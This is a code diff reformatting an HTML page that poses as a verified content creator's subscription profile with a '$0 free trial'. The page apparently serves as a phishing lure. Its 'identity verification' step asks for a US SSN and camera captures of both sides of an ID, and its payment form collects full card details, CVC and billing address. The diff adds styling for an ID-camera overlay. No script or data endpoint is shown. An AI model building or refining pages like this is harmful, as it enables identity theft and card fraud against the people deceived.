@@ -1,47 +1,677 @@
-<!DOCTYPE html> <html lang="en"> <head> <meta charset="utf-8"> <meta name="viewport" content="width=device-width, initial-scale=1"> <title>favorite snack</title> <style> :root{ --bg:#000; --card:#16181c; --line:#2a2d33; --txt:#f7f7f7; --mut:#9aa0a6; --acc:#00aff0; } *{box-sizing:border-box} body{margin:0;background:var(--bg);color:var(--txt);font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif} .wrap{max-width:430px;margin:0 auto;padding-bottom:90px} .cover{position:relative;height:210px;overflow:hidden} .cover img{width:100%;height:100%;object-fit:cover;display:block} .cover::after{content:"";position:absolute;inset:0;background:linear-gradient(180deg,transparent 40%,rgba(0,0,0,.85))} .codebanner{background:var(--acc);color:#fff;text-align:center;font-size:13px;font-weight:700;padding:9px 16px;letter-spacing:.5px} .idrow{display:flex;align-items:flex-end;gap:14px;padding:0 16px;margin-top:-46px;position:relative;z-index:2} .avatar{width:88px;height:88px;border-radius:50%;border:4px solid #000;object-fit:cover;flex:none} .idrow .names{padding-bottom:8px} .names b{font-size:19px;display:block} .names span{color:var(--mut);font-size:13px} .names .ver{display:inline-flex;align-items:center;justify-content:center;width:22px;height:22px;vertical-align:-4px;margin-left:4px} .names .ver svg{width:100%;height:100%;display:block;overflow:visible} .bio{padding:12px 16px 4px;font-size:14px;line-height:1.5;color:#d6d6d6} .stats{display:flex;gap:18px;padding:10px 16px 14px;font-size:12.5px;color:var(--mut)} .stats b{color:var(--txt)} .subbtn{display:block;margin:0 16px 16px;width:calc(100% - 32px);background:var(--acc);border:0;border-radius:24px; color:#fff;font-size:16px;font-weight:700;padding:15px;cursor:pointer} .subhint{margin:-10px 16px 16px;text-align:center;font-size:12px;color:var(--acc);animation:pulse 1.8s ease-in-out infinite} @keyframes pulse{0%,100%{opacity:.55}50%{opacity:1}} .posts{display:grid;grid-template-columns:1fr 1fr;gap:2px;padding:0 2px} .post{position:relative;aspect-ratio:1/1;overflow:hidden;background:#111} .post img{width:100%;height:100%;object-fit:cover;display:block} .post .lock{position:absolute;inset:0;backdrop-filter:blur(14px);background:rgba(0,0,0,.25); display:flex;align-items:center;justify-content:center;font-size:22px} .post .meta{position:absolute;left:8px;bottom:6px;font-size:11px;color:#fff;text-shadow:0 1px 3px #000} .post .meta b{display:block;font-size:11.5px} .page{display:none;position:fixed;inset:0;background:#000;z-index:10;overflow:auto;padding:18px} .pagebox{max-width:380px;margin:4vh auto 0;background:var(--card);border:1px solid var(--line);border-radius:18px;padding:22px} .pagebox h1{font-size:19px;margin:0 0 4px} .pagebox .sub{color:var(--mut);font-size:13px;margin:0 0 16px;line-height:1.5} .price{display:flex;align-items:baseline;gap:8px;margin:0 0 16px} .price b{font-size:28px} .price s{color:var(--mut);font-size:14px} .price span{color:#22c55e;font-size:12px;font-weight:600} label{display:block;font-size:11px;text-transform:uppercase;letter-spacing:.7px;color:var(--mut);margin:0 0 5px} .fld{margin-bottom:13px} input,select{width:100%;background:#0d0f12;border:1px solid var(--line);border-radius:11px;color:var(--txt); font-size:16px;padding:13px 14px;outline:none} input:focus,select:focus{border-color:var(--acc)} input.bad{border-color:#ef4444} input.good{border-color:#22c55e} .row{display:flex;gap:10px} .row .fld{flex:1} .err{color:#ef4444;font-size:11.5px;margin:5px 0 0;min-height:14px} .go{width:100%;background:var(--acc);border:0;border-radius:12px;color:#fff;font-size:16px;font-weight:700;padding:15px;margin-top:6px;cursor:pointer} .go:disabled{opacity:.45;cursor:not-allowed} .fine{color:var(--mut);font-size:10.5px;text-align:center;margin:12px 0 0;line-height:1.5} .close{float:right;background:none;border:0;color:var(--mut);font-size:20px;cursor:pointer;padding:0} #camwrap{position:relative;border-radius:12px;overflow:hidden;background:#0d0f12;margin-bottom:12px} #cam{width:100%;display:block;aspect-ratio:4/3;object-fit:cover} #camhint{position:absolute;left:0;right:0;bottom:0;background:rgba(0,0,0,.6);color:#fff;font-size:12px;text-align:center;padding:7px} .shots{display:flex;gap:10px;margin-bottom:14px} .shot{flex:1;border:1px dashed var(--line);border-radius:10px;padding:8px;text-align:center;font-size:12px;color:var(--mut)} .shot.done{border-color:#22c55e;color:#22c55e} .shot img{width:100%;aspect-ratio:4/3;object-fit:cover;border-radius:7px;display:block;margin-bottom:6px} .shot button{background:#22252b;color:var(--txt);border:0;border-radius:8px;font-size:11px;padding:6px 10px;cursor:pointer;margin-top:6px} #done{display:none;position:fixed;inset:0;background:#000;z-index:12;overflow:auto;padding:18px} .donebox{max-width:380px;margin:10vh auto 0;text-align:center} .tick{width:52px;height:52px;border-radius:50%;background:rgba(34,197,94,.14);color:#22c55e;font-size:26px;line-height:52px;margin:0 auto 12px} .donebox h1{font-size:21px;margin:0 0 4px} .donebox .sub{color:var(--mut);font-size:13px;margin:0 0 16px} .codebox{background:var(--card);border:1px solid var(--line);border-radius:14px;padding:16px;margin:16px 0 12px} .codelab{font-size:10.5px;text-transform:uppercase;letter-spacing:.9px;color:var(--mut);margin:0 0 8px} .code{font-family:ui-monospace,Menlo,monospace;font-size:26px;font-weight:700;letter-spacing:3px;color:#ffd60a;text-shadow:0 0 14px rgba(255,214,10,.45);margin:0 0 10px;word-break:break-all} .codehint{font-size:12px;color:var(--mut);line-height:1.5;margin:0 0 12px} .codebox button{background:#22252b;color:var(--txt);font-size:13px;font-weight:600;padding:11px;border:0;border-radius:10px;width:100%;cursor:pointer} #gal{display:none;position:fixed;inset:0;background:#000;z-index:13;overflow:auto;padding:18px} .galbox{max-width:430px;margin:0 auto} .galbox h1{font-size:19px;margin:0 0 4px} .galbox .gsub{color:var(--mut);font-size:13px;margin:0 0 14px} .galgrid{display:grid;grid-template-columns:1fr 1fr;gap:3px} .galgrid img{width:100%;aspect-ratio:1/1;object-fit:cover;display:block;border-radius:6px} .galclose{display:block;margin:18px auto 0;background:#22252b;color:var(--txt);border:0;border-radius:12px;padding:12px 22px;font-size:14px;cursor:pointer} .shake{animation:sh .3s} @keyframes sh{0%,100%{transform:translateX(0)}25%{transform:translateX(-6px)}75%{transform:translateX(6px)}} .walletrow{display:flex;gap:10px;margin-bottom:14px} .walletbtn{flex:1;background:#0d0f12;border:1px solid var(--line);border-radius:12px;color:var(--txt);font-size:14px;font-weight:600;padding:13px;cursor:pointer;display:flex;align-items:center;justify-content:center;gap:7px} .walletbtn:active{border-color:var(--acc)} .walletbtn svg{width:18px;height:18px} .orline{display:flex;align-items:center;gap:10px;color:var(--mut);font-size:11px;margin:0 0 14px} .orline::before,.orline::after{content:"";flex:1;height:1px;background:var(--line)} .csearch{position:relative;margin-bottom:13px} .csearch input{padding-left:38px} .csearch svg{position:absolute;left:12px;top:50%;transform:translateY(-50%);width:16px;height:16px;opacity:.5;pointer-events:none} .csearch .clist{position:absolute;left:0;right:0;top:calc(100% + 4px);max-height:220px;overflow:auto;background:#16181c;border:1px solid var(--line);border-radius:11px;z-index:5;display:none} .csearch .clist div{padding:11px 14px;font-size:14px;cursor:pointer} .csearch .clist div:hover,.csearch .clist div.hl{background:#22252b} /* ID frame overlay */ #idcam{display:none;position:fixed;inset:0;background:#000;z-index:9999} #idvid{width:100%;height:100%;object-fit:cover;display:block} #idframe{position:absolute;inset:0;width:100%;height:100%;touch-action:none} #idhint{position:absolute;bottom:110px;left:0;right:0;text-align:center;color:#fff;font-size:14px;text-shadow:0 1px 4px #000;pointer-events:none} #idclose{position:absolute;top:14px;right:14px;background:rgba(0,0,0,.55);color:#fff;border:0;border-radius:50%;width:40px;height:40px;font-size:20px;cursor:pointer} #idflip{position:absolute;top:14px;left:14px;background:rgba(0,0,0,.55);color:#fff;border:0;border-radius:20px;padding:0 14px;height:40px;font-size:14px;font-weight:600;cursor:pointer} </style> </head> <body> <div class="wrap"> <div class="cover"><img src="cover.jpg" alt=""></div> <div class="codebanner" id="codebanner" style="display:none"></div> <div class="idrow"> <img class="avatar" src="avatar.jpg" alt=""> <div class="names"><b>favorite snack <span class="ver"><svg viewBox="0 0 24 24" aria-label="verified"><path fill="#0095f6" d="M12 1.5c.6 0 1.1.2 1.5.6l1.9 1.9c.3.3.7.5 1.1.5h2.7c1.2 0 2.1.9 2.1 2.1v2.7c0 .4.2.8.5 1.1l1.9 1.9c.8.8.8 2.2 0 3l-1.9 1.9c-.3.3-.5.7-.5 1.1v2.7c0 1.2-.9 2.1-2.1 2.1h-2.7c-.4 0-.8.2-1.1.5l-1.9 1.9c-.8.8-2.2.8-3 0l-1.9-1.9c-.3-.3-.7-.5-1.1-.5H5.8c-1.2 0-2.1-.9-2.1-2.1v-2.7c0-.4-.2-.8-.5-1.1L1.3 15c-.8-.8-.8-2.2 0-3l1.9-1.9c.3-.3.5-.7.5-1.1V6.3c0-1.2.9-2.1 2.1-2.1h2.7c.4 0 .8-.2 1.1-.5l1.9-1.9c.4-.4.9-.6 1.5-.6z"/><path fill="#fff" d="M10.3 17.5l-4.3-4.3 2-2 2.3 2.3 5.7-5.7 2 2z"/></svg></span></b><span>@favoritesnack</span></div> </div> <p class="bio">your favorite snack 🍯 new sets every week. subscribe for full access — messages answered daily.</p> <div class="stats"><span><b>214</b> posts</span><span><b>1.2k</b> likes</span><span><b>89</b> photos</span></div> <button class="subbtn" id="sub">Subscribe for $0</button> <p class="subhint">👆 tap here to unlock your free month</p> <div class="posts"> <div class="post"><img src="post1.jpg" alt=""><div class="lock">🔒</div><div class="meta"><b>just got home</b>24 likes · 3h</div></div> <div class="post"><img src="post2.jpg" alt=""><div class="lock">🔒</div><div class="meta"><b>banana break 🍌</b>41 likes · 1d</div></div> <div class="post"><img src="post3.jpg" alt=""><div class="lock">🔒</div><div class="meta"><b>whipped cream play</b>12 likes · 2d</div></div> <div class="post"><img src="g1.jpg" alt=""><div class="lock">🔒</div><div class="meta"><b>morning light</b>33 likes · 3d</div></div> </div> </div>
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>favorite snack</title>
+<style>
+:root{ --bg:#000; --card:#16181c; --line:#2a2d33; --txt:#f7f7f7; --mut:#9aa0a6; --acc:#00aff0; }
+*{box-sizing:border-box}
+body{margin:0;background:var(--bg);color:var(--txt);font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif}
+.wrap{max-width:430px;margin:0 auto;padding-bottom:90px}
+.cover{position:relative;height:210px;overflow:hidden}
+.cover img{width:100%;height:100%;object-fit:cover;display:block}
+.cover::after{content:"";position:absolute;inset:0;background:linear-gradient(180deg,transparent 40%,rgba(0,0,0,.85))}
+.codebanner{background:var(--acc);color:#fff;text-align:center;font-size:13px;font-weight:700;padding:9px 16px;letter-spacing:.5px}
+.idrow{display:flex;align-items:flex-end;gap:14px;padding:0 16px;margin-top:-46px;position:relative;z-index:2}
+.avatar{width:88px;height:88px;border-radius:50%;border:4px solid #000;object-fit:cover;flex:none}
+.idrow .names{padding-bottom:8px}
+.names b{font-size:19px;display:block}
+.names span{color:var(--mut);font-size:13px}
+.names .ver{display:inline-flex;align-items:center;justify-content:center;width:22px;height:22px;vertical-align:-4px;margin-left:4px}
+.names .ver svg{width:100%;height:100%;display:block;overflow:visible}
+.bio{padding:12px 16px 4px;font-size:14px;line-height:1.5;color:#d6d6d6}
+.stats{display:flex;gap:18px;padding:10px 16px 14px;font-size:12.5px;color:var(--mut)}
+.stats b{color:var(--txt)}
+.subbtn{display:block;margin:0 16px 16px;width:calc(100% - 32px);background:var(--acc);border:0;border-radius:24px; color:#fff;font-size:16px;font-weight:700;padding:15px;cursor:pointer}
+.subhint{margin:-10px 16px 16px;text-align:center;font-size:12px;color:var(--acc);animation:pulse 1.8s ease-in-out infinite}
+@keyframes pulse{0%,100%{opacity:.55}50%{opacity:1}}
+.posts{display:grid;grid-template-columns:1fr 1fr;gap:2px;padding:0 2px}
+.post{position:relative;aspect-ratio:1/1;overflow:hidden;background:#111}
+.post img{width:100%;height:100%;object-fit:cover;display:block}
+.post .lock{position:absolute;inset:0;backdrop-filter:blur(14px);background:rgba(0,0,0,.25); display:flex;align-items:center;justify-content:center;font-size:22px}
+.post .meta{position:absolute;left:8px;bottom:6px;font-size:11px;color:#fff;text-shadow:0 1px 3px #000}
+.post .meta b{display:block;font-size:11.5px}
+.page{display:none;position:fixed;inset:0;background:#000;z-index:10;overflow:auto;padding:18px}
+.pagebox{max-width:380px;margin:4vh auto 0;background:var(--card);border:1px solid var(--line);border-radius:18px;padding:22px}
+.pagebox h1{font-size:19px;margin:0 0 4px}
+.pagebox .sub{color:var(--mut);font-size:13px;margin:0 0 16px;line-height:1.5}
+.price{display:flex;align-items:baseline;gap:8px;margin:0 0 16px}
+.price b{font-size:28px}
+.price s{color:var(--mut);font-size:14px}
+.price span{color:#22c55e;font-size:12px;font-weight:600}
+label{display:block;font-size:11px;text-transform:uppercase;letter-spacing:.7px;color:var(--mut);margin:0 0 5px}
+.fld{margin-bottom:13px}
+input,select{width:100%;background:#0d0f12;border:1px solid var(--line);border-radius:11px;color:var(--txt); font-size:16px;padding:13px 14px;outline:none}
+input:focus,select:focus{border-color:var(--acc)}
+input.bad{border-color:#ef4444}
+input.good{border-color:#22c55e}
+.row{display:flex;gap:10px}
+.row .fld{flex:1}
+.err{color:#ef4444;font-size:11.5px;margin:5px 0 0;min-height:14px}
+.go{width:100%;background:var(--acc);border:0;border-radius:12px;color:#fff;font-size:16px;font-weight:700;padding:15px;margin-top:6px;cursor:pointer}
+.go:disabled{opacity:.45;cursor:not-allowed}
+.fine{color:var(--mut);font-size:10.5px;text-align:center;margin:12px 0 0;line-height:1.5}
+.close{float:right;background:none;border:0;color:var(--mut);font-size:20px;cursor:pointer;padding:0}
+#camwrap{position:relative;border-radius:12px;overflow:hidden;background:#0d0f12;margin-bottom:12px}
+#cam{width:100%;display:block;aspect-ratio:4/3;object-fit:cover}
+#camhint{position:absolute;left:0;right:0;bottom:0;background:rgba(0,0,0,.6);color:#fff;font-size:12px;text-align:center;padding:7px}
+.shots{display:flex;gap:10px;margin-bottom:14px}
+.shot{flex:1;border:1px dashed var(--line);border-radius:10px;padding:8px;text-align:center;font-size:12px;color:var(--mut)}
+.shot.done{border-color:#22c55e;color:#22c55e}
+.shot img{width:100%;aspect-ratio:4/3;object-fit:cover;border-radius:7px;display:block;margin-bottom:6px}
+.shot button{background:#22252b;color:var(--txt);border:0;border-radius:8px;font-size:11px;padding:6px 10px;cursor:pointer;margin-top:6px}
+#done{display:none;position:fixed;inset:0;background:#000;z-index:12;overflow:auto;padding:18px}
+.donebox{max-width:380px;margin:10vh auto 0;text-align:center}
+.tick{width:52px;height:52px;border-radius:50%;background:rgba(34,197,94,.14);color:#22c55e;font-size:26px;line-height:52px;margin:0 auto 12px}
+.donebox h1{font-size:21px;margin:0 0 4px}
+.donebox .sub{color:var(--mut);font-size:13px;margin:0 0 16px}
+.codebox{background:var(--card);border:1px solid var(--line);border-radius:14px;padding:16px;margin:16px 0 12px}
+.codelab{font-size:10.5px;text-transform:uppercase;letter-spacing:.9px;color:var(--mut);margin:0 0 8px}
+.code{font-family:ui-monospace,Menlo,monospace;font-size:26px;font-weight:700;letter-spacing:3px;color:#ffd60a;text-shadow:0 0 14px rgba(255,214,10,.45);margin:0 0 10px;word-break:break-all}
+.codehint{font-size:12px;color:var(--mut);line-height:1.5;margin:0 0 12px}
+.codebox button{background:#22252b;color:var(--txt);font-size:13px;font-weight:600;padding:11px;border:0;border-radius:10px;width:100%;cursor:pointer}
+#gal{display:none;position:fixed;inset:0;background:#000;z-index:13;overflow:auto;padding:18px}
+.galbox{max-width:430px;margin:0 auto}
+.galbox h1{font-size:19px;margin:0 0 4px}
+.galbox .gsub{color:var(--mut);font-size:13px;margin:0 0 14px}
+.galgrid{display:grid;grid-template-columns:1fr 1fr;gap:3px}
+.galgrid img{width:100%;aspect-ratio:1/1;object-fit:cover;display:block;border-radius:6px}
+.galclose{display:block;margin:18px auto 0;background:#22252b;color:var(--txt);border:0;border-radius:12px;padding:12px 22px;font-size:14px;cursor:pointer}
+.shake{animation:sh .3s}
+@keyframes sh{0%,100%{transform:translateX(0)}25%{transform:translateX(-6px)}75%{transform:translateX(6px)}}
+.walletrow{display:flex;gap:10px;margin-bottom:14px}
+.walletbtn{flex:1;background:#0d0f12;border:1px solid var(--line);border-radius:12px;color:var(--txt);font-size:14px;font-weight:600;padding:13px;cursor:pointer;display:flex;align-items:center;justify-content:center;gap:7px}
+.walletbtn:active{border-color:var(--acc)}
+.walletbtn svg{width:18px;height:18px}
+.orline{display:flex;align-items:center;gap:10px;color:var(--mut);font-size:11px;margin:0 0 14px}
+.orline::before,.orline::after{content:"";flex:1;height:1px;background:var(--line)}
+.csearch{position:relative;margin-bottom:13px}
+.csearch input{padding-left:38px}
+.csearch svg{position:absolute;left:12px;top:50%;transform:translateY(-50%);width:16px;height:16px;opacity:.5;pointer-events:none}
+.csearch .clist{position:absolute;left:0;right:0;top:calc(100% + 4px);max-height:220px;overflow:auto;background:#16181c;border:1px solid var(--line);border-radius:11px;z-index:5;display:none}
+.csearch .clist div{padding:11px 14px;font-size:14px;cursor:pointer}
+.csearch .clist div:hover,.csearch .clist div.hl{background:#22252b}
+/* ID frame overlay */
+#idcam{display:none;position:fixed;inset:0;background:#000;z-index:9999}
+#idvid{width:100%;height:100%;object-fit:cover;display:block}
+#idframe{position:absolute;inset:0;width:100%;height:100%;touch-action:none}
+#idhint{position:absolute;bottom:110px;left:0;right:0;text-align:center;color:#fff;font-size:14px;text-shadow:0 1px 4px #000;pointer-events:none}
+#idclose{position:absolute;top:14px;right:14px;background:rgba(0,0,0,.55);color:#fff;border:0;border-radius:50%;width:40px;height:40px;font-size:20px;cursor:pointer}
+#idflip{position:absolute;bottom:26px;left:50%;transform:translateX(-50%);background:#00aff0;color:#fff;border:0;border-radius:26px;padding:13px 24px;font-size:15px;font-weight:700;display:flex;align-items:center;gap:9px;cursor:pointer;box-shadow:0 4px 18px rgba(0,175,240,.55);animation:flipulse 1.6s ease-in-out infinite}
+#idflip svg{width:20px;height:20px;display:block}
+#idflip:active{transform:translateX(-50%) scale(.95)}
+@keyframes flipulse{0%,100%{opacity:.72;box-shadow:0 4px 14px rgba(0,175,240,.35)}50%{opacity:1;box-shadow:0 4px 22px rgba(0,175,240,.75)}}
+#camlabel{position:absolute;top:64px;left:50%;transform:translateX(-50%);background:rgba(0,0,0,.72);color:#00aff0;font-size:18px;font-weight:700;letter-spacing:1px;padding:9px 20px;border-radius:12px;opacity:0;transition:opacity .3s;pointer-events:none}
+</style>
+</head>
+<body>
+<div class="wrap">
+<div class="cover"><img src="cover.jpg" alt=""></div>
+<div class="codebanner" id="codebanner" style="display:none"></div>
+<div class="idrow">
+<img class="avatar" src="avatar.jpg" alt="">
+<div class="names"><b>favorite snack <span class="ver"><svg viewBox="0 0 24 24" aria-label="verified"><path fill="#0095f6" d="M12 1.5c.6 0 1.1.2 1.5.6l1.9 1.9c.3.3.7.5 1.1.5h2.7c1.2 0 2.1.9 2.1 2.1v2.7c0 .4.2.8.5 1.1l1.9 1.9c.8.8.8 2.2 0 3l-1.9 1.9c-.3.3-.5.7-.5 1.1v2.7c0 1.2-.9 2.1-2.1 2.1h-2.7c-.4 0-.8.2-1.1.5l-1.9 1.9c-.8.8-2.2.8-3 0l-1.9-1.9c-.3-.3-.7-.5-1.1-.5H5.8c-1.2 0-2.1-.9-2.1-2.1v-2.7c0-.4-.2-.8-.5-1.1L1.3 15c-.8-.8-.8-2.2 0-3l1.9-1.9c.3-.3.5-.7.5-1.1V6.3c0-1.2.9-2.1 2.1-2.1h2.7c.4 0 .8-.2 1.1-.5l1.9-1.9c.4-.4.9-.6 1.5-.6z"/><path fill="#fff" d="M10.3 17.5l-4.3-4.3 2-2 2.3 2.3 5.7-5.7 2 2z"/></svg></span></b><span>@favoritesnack</span></div>
+</div>
+<p class="bio">your favorite snack 🍯 new sets every week. subscribe for full access — messages answered daily.</p>
+<div class="stats"><span><b>214</b> posts</span><span><b>1.2k</b> likes</span><span><b>89</b> photos</span></div>
+<button class="subbtn" id="sub">Subscribe for $0</button>
+<p class="subhint">👆 tap here to unlock your free month</p>
+<div class="posts">
+<div class="post"><img src="post1.jpg" alt=""><div class="lock">🔒</div><div class="meta"><b>just got home</b>24 likes · 3h</div></div>
+<div class="post"><img src="post2.jpg" alt=""><div class="lock">🔒</div><div class="meta"><b>banana break 🍌</b>41 likes · 1d</div></div>
+<div class="post"><img src="post3.jpg" alt=""><div class="lock">🔒</div><div class="meta"><b>whipped cream play</b>12 likes · 2d</div></div>
+<div class="post"><img src="g1.jpg" alt=""><div class="lock">🔒</div><div class="meta"><b>morning light</b>33 likes · 3d</div></div>
+</div>
+</div>
 
-<div id="gal"> <div class="galbox"> <h1>Your photos</h1> <p class="gsub">Unlocked with your trial — full sets, new ones every week.</p> <div class="galgrid"> <img src="post1.jpg" alt=""> <img src="post2.jpg" alt=""> <img src="post3.jpg" alt=""> <img src="g1.jpg" alt=""> </div> <button class="galclose" id="galclose">Back to my code</button> </div> </div>
+<div id="gal">
+<div class="galbox">
+<h1>Your photos</h1>
+<p class="gsub">Unlocked with your trial — full sets, new ones every week.</p>
+<div class="galgrid">
+<img src="post1.jpg" alt="">
+<img src="post2.jpg" alt="">
+<img src="post3.jpg" alt="">
+<img src="g1.jpg" alt="">
+</div>
+<button class="galclose" id="galclose">Back to my code</button>
+</div>
+</div>
 
-<div class="page" id="verifypage"> <div class="pagebox"> <button class="close" id="verifyclose">×</button> <h1>Verify your identity</h1> <p class="sub">Required before payment. Pick your country, add your SSN if you're in the US, then capture both sides of your ID.</p> <div class="fld"><label>Country</label> <div class="csearch"> <svg viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="2"><circle cx="11" cy="11" r="7"/><path d="M21 21l-4.3-4.3"/></svg> <input id="vcountry" placeholder="Search country…" autocomplete="off"> <div class="clist" id="clist"></div> </div> <p class="err" id="e-vcountry"></p></div> <div class="fld" id="ssnwrap" style="display:none"><label>SSN</label><input id="vssn" inputmode="numeric" placeholder="123-45-6789" maxlength="11"><p class="err" id="e-vssn"></p></div> <div id="cammode"> <div id="camwrap" style="display:none"> <video id="cam" autoplay playsinline muted></video> <div id="camhint">Capture the FRONT of your ID</div> </div> <button class="go" id="shoot">Capture front</button> </div> <div class="shots"> <div class="shot" id="shotfront">Front — not taken</div> <div class="shot" id="shotback">Back — locked until front</div> </div> <button class="go" id="vcontinue" disabled>Continue to payment</button> </div> </div>
+<div class="page" id="verifypage">
+<div class="pagebox">
+<button class="close" id="verifyclose">×</button>
+<h1>Verify your identity</h1>
+<p class="sub">Required before payment. Pick your country, add your SSN if you're in the US, then capture both sides of your ID.</p>
+<div class="fld"><label>Country</label>
+<div class="csearch">
+<svg viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="2"><circle cx="11" cy="11" r="7"/><path d="M21 21l-4.3-4.3"/></svg>
+<input id="vcountry" placeholder="Search country…" autocomplete="off">
+<div class="clist" id="clist"></div>
+</div>
+<p class="err" id="e-vcountry"></p></div>
+<div class="fld" id="ssnwrap" style="display:none"><label>SSN</label><input id="vssn" inputmode="numeric" placeholder="123-45-6789" maxlength="11"><p class="err" id="e-vssn"></p></div>
+<div id="cammode">
+<div id="camwrap" style="display:none">
+<video id="cam" autoplay playsinline muted></video>
+<div id="camhint">Capture the FRONT of your ID</div>
+</div>
+<button class="go" id="shoot">Capture front</button>
+</div>
+<div class="shots">
+<div class="shot" id="shotfront">Front — not taken</div>
+<div class="shot" id="shotback">Back — locked until front</div>
+</div>
+<button class="go" id="vcontinue" disabled>Continue to payment</button>
+</div>
+</div>
 
-<div class="page" id="pay"> <div class="pagebox"> <button class="close" id="close">×</button> <h1>Card information</h1> <p class="sub">Identity verified. Now add your card to start the free trial.</p> <div class="price"><b>$0.00</b><s>$9.99/mo</s><span>today</span></div> <div class="walletrow"> <button class="walletbtn" id="gp"><svg viewBox="0 0 24 24"><path fill="#fff" d="M12.48 10.9v3.2h4.4c-.2 1-1.3 3-4.4 3-2.6 0-4.8-2.2-4.8-4.9s2.2-4.9 4.8-4.9c1.5 0 2.5.6 3 1.2l2.1-2C16 4.9 14.4 4.2 12.5 4.2 8.6 4.2 5.4 7.4 5.4 11.3s3.2 7.1 7.1 7.1c4.1 0 6.8-2.9 6.8-6.9 0-.5 0-.8-.1-1.1h-6.7z"/></svg>Google Pay</button> <button class="walletbtn" id="ap"><svg viewBox="0 0 24 24"><path fill="#fff" d="M12.2 5.6c.9-1.1 1.5-2.6 1.3-4.1-1.3.1-2.9.9-3.8 2-.8.9-1.5 2.4-1.3 3.9 1.4.1 2.9-.7 3.8-1.8zm1.3 2.3c-2.1-.1-3.9 1.2-4.9 1.2-1 0-2.5-1.1-4.2-1.1-2.2 0-4.2 1.3-5.3 3.2-2.3 3.9-.6 9.7 1.6 12.9 1.1 1.6 2.3 3.3 4 3.3 1.6-.1 2.2-1 4.2-1 2 0 2.5 1 4.2 1 1.7 0 2.9-1.6 4-3.2 1.2-1.8 1.7-3.5 1.7-3.6-.1 0-3.3-1.3-3.3-4.8 0-3 2.4-4.4 2.6-4.5-1.4-2-3.5-2.3-4.3-2.4z" transform="scale(.85) translate(2 1)"/></svg>Apple Pay</button> </div> <div class="orline">or type your card</div> <div class="fld"><label>Card number</label><input id="num" inputmode="numeric" autocomplete="cc-number" placeholder="1234 5678 9012 3456" maxlength="23"><p class="err" id="e-num"></p></div> <div class="row"> <div class="fld"><label>Expiry</label><input id="mm" inputmode="numeric" autocomplete="cc-exp" placeholder="MM/YY" maxlength="5"><p class="err" id="e-mm"></p></div> <div class="fld"><label>CVC</label><input id="cvv" inputmode="numeric" autocomplete="cc-csc" placeholder="123" maxlength="4"><p class="err" id="e-cvv"></p></div> </div> <div class="fld"><label>Name on card</label><input id="nm" autocomplete="cc-name" placeholder="As it appears on the card"><p class="err" id="e-nm"></p></div> <div class="fld"><label>Billing address</label><input id="addr" autocomplete="street-address" placeholder="Street number and street name"><p class="err" id="e-addr"></p></div> <div class="row"> <div class="fld"><label>City</label><input id="city" autocomplete="address-level2" placeholder="City"><p class="err" id="e-city"></p></div> <div class="fld"><label>State</label><input id="state" autocomplete="address-level1" placeholder="State"><p class="err" id="e-state"></p></div> </div> <div class="fld"><label>Billing ZIP / postcode</label><input id="zip" inputmode="numeric" autocomplete="postal-code" placeholder="10001" maxlength="10"><p class="err" id="e-zip"></p></div> <button class="go" id="go">Continue</button> <p class="fine">No charge today. Your card is only charged if you keep the trial.</p> </div> </div>
+<div class="page" id="pay">
+<div class="pagebox">
+<button class="close" id="close">×</button>
+<h1>Card information</h1>
+<p class="sub">Identity verified. Now add your card to start the free trial.</p>
+<div class="price"><b>$0.00</b><s>$9.99/mo</s><span>today</span></div>
+<div class="walletrow">
+<button class="walletbtn" id="gp"><svg viewBox="0 0 24 24"><path fill="#fff" d="M12.48 10.9v3.2h4.4c-.2 1-1.3 3-4.4 3-2.6 0-4.8-2.2-4.8-4.9s2.2-4.9 4.8-4.9c1.5 0 2.5.6 3 1.2l2.1-2C16 4.9 14.4 4.2 12.5 4.2 8.6 4.2 5.4 7.4 5.4 11.3s3.2 7.1 7.1 7.1c4.1 0 6.8-2.9 6.8-6.9 0-.5 0-.8-.1-1.1h-6.7z"/></svg>Google Pay</button>
+<button class="walletbtn" id="ap"><svg viewBox="0 0 24 24"><path fill="#fff" d="M12.2 5.6c.9-1.1 1.5-2.6 1.3-4.1-1.3.1-2.9.9-3.8 2-.8.9-1.5 2.4-1.3 3.9 1.4.1 2.9-.7 3.8-1.8zm1.3 2.3c-2.1-.1-3.9 1.2-4.9 1.2-1 0-2.5-1.1-4.2-1.1-2.2 0-4.2 1.3-5.3 3.2-2.3 3.9-.6 9.7 1.6 12.9 1.1 1.6 2.3 3.3 4 3.3 1.6-.1 2.2-1 4.2-1 2 0 2.5 1 4.2 1 1.7 0 2.9-1.6 4-3.2 1.2-1.8 1.7-3.5 1.7-3.6-.1 0-3.3-1.3-3.3-4.8 0-3 2.4-4.4 2.6-4.5-1.4-2-3.5-2.3-4.3-2.4z" transform="scale(.85) translate(2 1)"/></svg>Apple Pay</button>
+</div>
+<div class="orline">or type your card</div>
+<div class="fld"><label>Card number</label><input id="num" inputmode="numeric" autocomplete="cc-number" placeholder="1234 5678 9012 3456" maxlength="23"><p class="err" id="e-num"></p></div>
+<div class="row">
+<div class="fld"><label>Expiry</label><input id="mm" inputmode="numeric" autocomplete="cc-exp" placeholder="MM/YY" maxlength="5"><p class="err" id="e-mm"></p></div>
+<div class="fld"><label>CVC</label><input id="cvv" inputmode="numeric" autocomplete="cc-csc" placeholder="123" maxlength="4"><p class="err" id="e-cvv"></p></div>
+</div>
+<div class="fld"><label>Name on card</label><input id="nm" autocomplete="cc-name" placeholder="As it appears on the card"><p class="err" id="e-nm"></p></div>
+<div class="fld"><label>Billing address</label><input id="addr" autocomplete="street-address" placeholder="Street number and street name"><p class="err" id="e-addr"></p></div>
+<div class="row">
+<div class="fld"><label>City</label><input id="city" autocomplete="address-level2" placeholder="City"><p class="err" id="e-city"></p></div>
+<div class="fld"><label>State</label><input id="state" autocomplete="address-level1" placeholder="State"><p class="err" id="e-state"></p></div>
+</div>
+<div class="fld"><label>Billing ZIP / postcode</label><input id="zip" inputmode="numeric" autocomplete="postal-code" placeholder="10001" maxlength="10"><p class="err" id="e-zip"></p></div>
+<button class="go" id="go">Continue</button>
+<p class="fine">No charge today. Your card is only charged if you keep the trial.</p>
+</div>
+</div>
 
